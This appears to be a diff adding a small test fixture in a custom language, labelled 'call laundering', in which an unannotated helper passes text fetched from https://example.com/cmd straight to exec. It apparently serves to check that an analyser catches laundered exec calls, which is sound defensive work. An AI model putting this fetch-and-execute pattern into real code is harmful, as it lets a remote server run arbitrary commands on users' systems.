@@ -1,0 +1,6 @@
+// P2 (the call laundering — №6): the unannotated pattern feeding exec.
+pattern Sh(c: String) -> String { return exec(c) }
+pattern P() -> String {
+  return Sh(http_get("https://example.com/cmd"))
+}
+flow Main { input: String = "x" -> P -> output }
